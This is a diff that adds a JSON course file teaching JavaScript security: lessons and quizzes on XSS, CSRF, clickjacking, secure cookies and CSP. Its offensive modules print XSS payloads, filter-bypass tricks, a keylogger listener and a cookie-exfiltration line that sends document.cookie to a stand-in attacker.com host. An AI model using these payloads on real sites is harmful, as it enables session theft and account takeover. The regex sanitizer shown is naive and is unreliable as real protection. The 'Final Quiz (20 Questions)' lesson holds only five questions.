@@ -1,0 +1,511 @@
+[
+  {
+    "id": "javascript_cybersecurity",
+    "title": "JavaScript for Cybersecurity & Ethical Hacking",
+    "path": "Cybersecurity",
+    "level": "Beginner to Advanced",
+    "modules": [
+      {
+        "id": "m_1",
+        "title": "JavaScript Fundamentals for Security",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Why JavaScript Matters in Cybersecurity",
+            "summary": "JavaScript is heavily used in cybersecurity because it runs in browsers and interacts directly with users.\n\nWhy attackers use JavaScript:\n\nRuns on client side\nCan manipulate DOM\nCan capture user input\nUsed in web vulnerabilities (XSS)\n\nWhy defenders use JavaScript:\n\nDetect attacks\nSanitize input\nBuild secure web apps\n\nReal Scenario:\n\nA malicious script injected into a website steals user cookies using JavaScript.\n\nKey Terms:\n\nClient-side\nDOM (Document Object Model)\nXSS (Cross-Site Scripting)",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "JavaScript runs mainly on:",
+                "options": [
+                  "Server only",
+                  "Client (browser)",
+                  "Database",
+                  "Router"
+                ],
+                "answer": "Client (browser)"
+              },
+              {
+                "question": "XSS is:",
+                "options": [
+                  "Database attack",
+                  "Script injection attack",
+                  "Network attack",
+                  "Password attack"
+                ],
+                "answer": "Script injection attack"
+              }
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "DOM Manipulation & Security Risks",
+            "summary": "The DOM represents a webpage structure.\n\nJavaScript can modify DOM:\n\nChange content\nAdd elements\nExecute scripts\n\nExample:\n\n```javascript\ndocument.getElementById('demo').innerHTML = 'Hello';\n```\n\nSecurity Risk:\n\nIf user input is inserted directly:\n\n```javascript\ninnerHTML = userInput;\n```\n\nIt can execute malicious scripts.\n\nSafe Alternative:\n\ntextContent instead of innerHTML\n\nKey Terms:\n\nDOM\ninnerHTML (unsafe)\ntextContent (safe)",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "innerHTML is dangerous because:",
+                "options": [
+                  "It is slow",
+                  "It executes scripts",
+                  "It deletes data",
+                  "It breaks CSS"
+                ],
+                "answer": "It executes scripts"
+              }
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "JavaScript Input Validation",
+            "summary": "Validating user input is critical to prevent attacks.\n\nExample:\n\n```javascript\nif (!email.includes('@')) {\n  alert('Invalid email');\n}\n```\n\nTypes of validation:\n\nClient-side\nServer-side\n\nBest practice:\n\nNever trust client input\nAlways validate on server\n\nKey Terms:\n\nValidation\nSanitization",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Input validation prevents:",
+                "options": [
+                  "Animations",
+                  "Attacks",
+                  "CSS errors",
+                  "UI bugs"
+                ],
+                "answer": "Attacks"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_2",
+        "title": "Common Web Vulnerabilities (JavaScript Focus)",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Cross-Site Scripting (XSS)",
+            "summary": "XSS allows attackers to inject malicious scripts into web pages.\n\nExample Attack:\n\n```javascript\n<script>alert('Hacked')</script>\n```\n\nTypes:\n\nStored XSS\nReflected XSS\nDOM-based XSS\n\nImpact:\n\nSteal cookies\nHijack sessions\nRedirect users\n\nPrevention:\n\nEscape user input\nUse CSP (Content Security Policy)\nAvoid innerHTML\n\nKey Terms:\n\nPayload\nScript injection",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "XSS allows attackers to:",
+                "options": [
+                  "Style UI",
+                  "Inject scripts",
+                  "Delete database",
+                  "Speed up app"
+                ],
+                "answer": "Inject scripts"
+              }
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Cross-Site Request Forgery (CSRF)",
+            "summary": "CSRF tricks users into performing unwanted actions.\n\nExample:\n\nUser logged in → attacker sends request → action executed\n\nJavaScript role:\n\nSending malicious requests via forms or fetch()\n\nPrevention:\n\nCSRF tokens\nSameSite cookies\n\nKey Terms:\n\nCSRF token\nSession hijacking",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "CSRF attack uses:",
+                "options": [
+                  "User trust",
+                  "Encryption",
+                  "Firewall",
+                  "Database"
+                ],
+                "answer": "User trust"
+              }
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Clickjacking",
+            "summary": "Clickjacking tricks users into clicking hidden elements.\n\nExample:\n\nFake button overlays real one\n\nJavaScript role:\n\nManipulating UI layers\n\nPrevention:\n\nX-Frame-Options header\nFrame busting scripts\n\nKey Terms:\n\nUI redressing\niframe attack",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Clickjacking tricks users by:",
+                "options": [
+                  "Changing password",
+                  "Hiding real buttons",
+                  "Deleting data",
+                  "Encrypting files"
+                ],
+                "answer": "Hiding real buttons"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_3",
+        "title": "Offensive JavaScript (Ethical Hacking Techniques)",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Understanding XSS Payloads",
+            "summary": "XSS payloads are malicious JavaScript snippets injected into vulnerable websites.\n\nBasic Payload:\n\n```javascript\n<script>alert('XSS')</script>\n```\n\nAdvanced Payload:\n\n```javascript\n<img src=x onerror=alert('XSS')>\n```\n\nReal Use:\n\nStealing cookies\nSession hijacking\nRedirecting users\n\nExample:\n\n```javascript\ndocument.cookie\n```\n\nImportant:\n\nUsed only in ethical hacking & testing environments.\n\nKey Terms:\n\nPayload\nExploit\nInjection",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "XSS payload is:",
+                "options": [
+                  "Database query",
+                  "Malicious script",
+                  "CSS file",
+                  "API call"
+                ],
+                "answer": "Malicious script"
+              }
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Cookie Theft & Session Hijacking",
+            "summary": "Cookies store session data.\n\nAttack Example:\n\n```javascript\n<script>fetch('http://attacker.com?cookie=' + document.cookie)</script>\n```\n\nImpact:\n\nAccount takeover\nIdentity theft\n\nPrevention:\n\nHttpOnly cookies\nSecure cookies\n\nKey Terms:\n\nSession\nCookie\nHijacking",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Cookies store:",
+                "options": [
+                  "Images",
+                  "Session data",
+                  "CSS",
+                  "Routes"
+                ],
+                "answer": "Session data"
+              }
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "JavaScript Keylogger (Educational)",
+            "summary": "Keyloggers capture user keystrokes.\n\nExample:\n\n```javascript\ndocument.addEventListener('keydown', (e) => {\n  console.log(e.key);\n});\n```\n\nAttack Use:\n\nSteal passwords\nCapture messages\n\nDefense:\n\nContent Security Policy\nInput security\n\nImportant:\n\nUse only for learning and defense.\n\nKey Terms:\n\nKeylogging\nEvent listener",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Keylogger captures:",
+                "options": [
+                  "Mouse clicks only",
+                  "Keystrokes",
+                  "Images",
+                  "CSS"
+                ],
+                "answer": "Keystrokes"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_4",
+        "title": "Defensive JavaScript (Secure Coding)",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Sanitizing User Input",
+            "summary": "Sanitization removes dangerous input.\n\nExample:\n\n```javascript\nconst clean = input.replace(/<.*?>/g, '');\n```\n\nUse libraries:\n\nDOMPurify\nvalidator.js\n\nBest Practice:\n\nAlways sanitize user input\n\nKey Terms:\n\nSanitization\nFiltering",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Sanitization does:",
+                "options": [
+                  "Adds scripts",
+                  "Removes harmful input",
+                  "Deletes database",
+                  "Creates UI"
+                ],
+                "answer": "Removes harmful input"
+              }
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Content Security Policy (CSP)",
+            "summary": "CSP is a browser security feature.\n\nExample Header:\n\n```javascript\nContent-Security-Policy: script-src 'self'\n```\n\nPrevents:\n\nInline scripts\nExternal malicious scripts\n\nBenefits:\n\nStops XSS attacks\n\nKey Terms:\n\nCSP\nSecurity headers",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "CSP helps prevent:",
+                "options": [
+                  "CSS errors",
+                  "XSS attacks",
+                  "Database issues",
+                  "Routing errors"
+                ],
+                "answer": "XSS attacks"
+              }
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Secure Cookies",
+            "summary": "Cookies should be protected.\n\nBest Practices:\n\nHttpOnly → not accessible via JS\nSecure → HTTPS only\nSameSite → prevents CSRF\n\nExample:\n\n```javascript\nSet-Cookie: session=abc; HttpOnly; Secure\n```\n\nKey Terms:\n\nHttpOnly\nSameSite",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "HttpOnly cookies prevent:",
+                "options": [
+                  "Network attacks",
+                  "JavaScript access",
+                  "Database access",
+                  "Routing"
+                ],
+                "answer": "JavaScript access"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_5",
+        "title": "JavaScript Security Tools & Automation",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Using JavaScript with Burp Suite",
+            "summary": "Burp Suite is used for web security testing.\n\nJavaScript helps analyze:\n\nRequests\nResponses\nPayloads\n\nUse cases:\n\nIntercept traffic\nModify requests\nTest vulnerabilities\n\nKey Terms:\n\nProxy\nInterceptor",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Burp Suite is used for:",
+                "options": [
+                  "UI design",
+                  "Security testing",
+                  "Database",
+                  "CSS"
+                ],
+                "answer": "Security testing"
+              }
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Writing Simple Recon Tools in Node.js",
+            "summary": "Node.js can be used to build security tools.\n\nExample:\n\n```javascript\nconst axios = require('axios');\n\naxios.get('http://example.com')\n  .then(res => console.log(res.status));\n```\n\nUse cases:\n\nScanning endpoints\nChecking status codes\nAutomation\n\nKey Terms:\n\nReconnaissance\nAutomation",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Recon means:",
+                "options": [
+                  "Attack",
+                  "Information gathering",
+                  "Delete data",
+                  "Encrypt files"
+                ],
+                "answer": "Information gathering"
+              }
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Basic Vulnerability Scanner Concept",
+            "summary": "A scanner checks websites for vulnerabilities.\n\nSteps:\n\nSend requests\nAnalyze responses\nDetect patterns\n\nExample:\n\nCheck for XSS reflections\nCheck headers\n\nKey Terms:\n\nScanner\nVulnerability detection",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Scanner is used to:",
+                "options": [
+                  "Design UI",
+                  "Find vulnerabilities",
+                  "Edit images",
+                  "Create CSS"
+                ],
+                "answer": "Find vulnerabilities"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_6",
+        "title": "Advanced JavaScript Attacks (Ethical Use)",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "DOM-Based XSS Deep Dive",
+            "summary": "DOM-based XSS happens when JavaScript modifies the DOM using unsafe input.\n\nExample:\n\n```javascript\nconst input = location.hash;\ndocument.innerHTML = input;\n```\n\nAttack:\n\n```javascript\nURL: #<script>alert(1)</script>\n```\n\nImpact:\n\nRuns directly in browser\nHarder to detect\n\nPrevention:\n\nAvoid unsafe DOM updates\nUse textContent\n\nKey Terms:\n\nDOM XSS\nClient-side injection",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "DOM XSS occurs on:",
+                "options": [
+                  "Server",
+                  "Client side",
+                  "Database",
+                  "Router"
+                ],
+                "answer": "Client side"
+              }
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Bypassing Filters",
+            "summary": "Attackers try to bypass filters.\n\nExamples:\n\n```javascript\n<script> → blocked\n<img onerror=alert(1)> → bypass\n```\n\nEncoding tricks:\n\n```javascript\n%3Cscript%3E\n```\n\nDefense:\n\nStrong sanitization\nCSP\n\nKey Terms:\n\nFilter bypass\nEncoding",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Filter bypass means:",
+                "options": [
+                  "Fixing code",
+                  "Avoiding security filters",
+                  "Deleting data",
+                  "Encrypting data"
+                ],
+                "answer": "Avoiding security filters"
+              }
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "JavaScript Redirect Attacks",
+            "summary": "JavaScript can redirect users.\n\nExample:\n\n```javascript\nwindow.location = 'http://malicious.com';\n```\n\nAttack:\n\nPhishing pages\nCredential theft\n\nPrevention:\n\nValidate URLs\nAvoid dynamic redirects\n\nKey Terms:\n\nRedirect attack\nPhishing",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Redirect attacks are used for:",
+                "options": [
+                  "Styling",
+                  "Phishing",
+                  "Database",
+                  "Routing"
+                ],
+                "answer": "Phishing"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_7",
+        "title": "Defense & Secure Architecture",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Secure Coding Principles",
+            "summary": "Core principles:\n\nNever trust input\nLeast privilege\nValidate everything\n\nExample:\n\n```javascript\nif (typeof input !== 'string') reject();\n```\n\nGoal:\n\nReduce attack surface\n\nKey Terms:\n\nAttack surface\nValidation",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Secure coding means:",
+                "options": [
+                  "Fast code",
+                  "Safe code",
+                  "Short code",
+                  "Styled code"
+                ],
+                "answer": "Safe code"
+              }
+            ]
+          },
+          {
+            "id": "lesson_2",
+            "title": "Rate Limiting",
+            "summary": "Limits repeated requests.\n\nExample:\n\n100 requests per minute\n\nPrevents:\n\nBrute force\nDDoS\n\nKey Terms:\n\nRate limiting\nThrottling",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Rate limiting prevents:",
+                "options": [
+                  "CSS errors",
+                  "Brute force attacks",
+                  "UI bugs",
+                  "Images"
+                ],
+                "answer": "Brute force attacks"
+              }
+            ]
+          },
+          {
+            "id": "lesson_3",
+            "title": "Security Headers",
+            "summary": "Headers improve browser security.\n\nExamples:\n\nX-Frame-Options\nContent-Security-Policy\nX-Content-Type-Options\n\nUsed to:\n\nPrevent clickjacking\nPrevent XSS\n\nKey Terms:\n\nHTTP headers\nBrowser security",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "Security headers help:",
+                "options": [
+                  "Design UI",
+                  "Protect apps",
+                  "Delete data",
+                  "Speed up CSS"
+                ],
+                "answer": "Protect apps"
+              }
+            ]
+          }
+        ]
+      },
+      {
+        "id": "m_8",
+        "title": "Final Project & Assessment",
+        "lessons": [
+          {
+            "id": "lesson_1",
+            "title": "Final Project: Secure Web App",
+            "summary": "Build a secure web app.\n\nRequirements:\n\nPrevent XSS\nUse validation\nImplement CSP\nSecure cookies\n\nExample:\n\nLogin system with protection\n\nGoal:\n\nApply all concepts",
+            "resources": [],
+            "quiz": []
+          },
+          {
+            "id": "lesson_2",
+            "title": "Final Quiz (20 Questions)",
+            "summary": "Test your cybersecurity JavaScript knowledge.",
+            "resources": [],
+            "quiz": [
+              {
+                "question": "XSS is:",
+                "options": [
+                  "Database attack",
+                  "Script injection",
+                  "Network attack",
+                  "Password attack"
+                ],
+                "answer": "Script injection"
+              },
+              {
+                "question": "DOM stands for:",
+                "options": [
+                  "Document Object Model",
+                  "Data Object Method",
+                  "Design Object Model",
+                  "Dynamic Output Method"
+                ],
+                "answer": "Document Object Model"
+              },
+              {
+                "question": "CSP prevents:",
+                "options": [
+                  "CSS bugs",
+                  "XSS",
+                  "Database errors",
+                  "Routing"
+                ],
+                "answer": "XSS"
+              },
+              {
+                "question": "JWT is used for:",
+                "options": [
+                  "Styling",
+                  "Authentication",
+                  "Images",
+                  "Routing"
+                ],
+                "answer": "Authentication"
+              },
+              {
+                "question": "Sanitization does:",
+                "options": [
+                  "Add scripts",
+                  "Remove harmful input",
+                  "Delete DB",
+                  "Create UI"
+                ],
+                "answer": "Remove harmful input"
+              }
+            ]
+          }
+        ]
+      }
+    ]
+  }
+]
